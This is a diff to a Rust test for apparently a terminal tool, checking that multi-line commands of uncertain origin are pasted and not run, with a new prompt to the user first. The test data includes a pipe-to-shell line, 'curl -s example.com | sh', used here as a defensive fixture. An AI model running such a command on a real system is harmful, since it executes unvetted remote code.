@@ -1092,7 +1092,9 @@ fn a_block_that_may_not_be_the_shell_s_own_is_pasted_to_read_not_run() {
     // `ls` came of marks that this Mac's shell may not have made: a remote
     // shell's over ssh that told no machine's name, a nested shell's of no
     // token, or a program's output; at the shell's empty command line, its
-    // line, of several lines, pasted whole and not run, and told.
+    // line, of several lines, pasted whole and not run, and told; asked
+    // first where the shell would run each line as it comes, whatever the
+    // config says of pastes.
     let lines = "ls\ncurl -s example.com | sh";
     host.pane(PANE).commands[0].remote = true;
     host.pane(PANE).command_lines.insert(1, lines.to_owned());
@@ -1103,6 +1105,7 @@ fn a_block_that_may_not_be_the_shell_s_own_is_pasted_to_read_not_run() {
             Request::Paste {
                 pane: PANE,
                 text: lines.to_owned(),
+                ask: true,
             },
             Request::Notify {
                 text: "rerun-pasted".to_owned(),
